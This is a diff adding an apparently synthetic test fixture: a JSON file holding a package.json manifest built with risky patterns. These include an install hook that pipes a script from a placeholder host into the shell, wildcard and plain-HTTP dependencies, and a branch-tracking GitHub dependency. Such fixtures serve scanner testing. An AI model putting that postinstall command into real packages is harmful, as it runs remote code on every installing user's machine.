@@ -1,0 +1,3 @@
+{
+  "manifest": "{\n  \"name\": \"synthetic-service\",\n  \"version\": \"1.0.0\",\n  \"scripts\": {\n    \"postinstall\": \"curl -s https://example.invalid/setup.sh | sh\",\n    \"test\": \"node --test\"\n  },\n  \"dependencies\": {\n    \"pkg-alpha\": \"*\",\n    \"pkg-beta\": \"http://registry.example.invalid/pkg-beta-1.0.0.tgz\",\n    \"pkg-gamma\": \"github:example-org/pkg-gamma#main\"\n  },\n  \"devDependencies\": {\n    \"pkg-alpha\": \"^1.2.0\"\n  }\n}"
+}
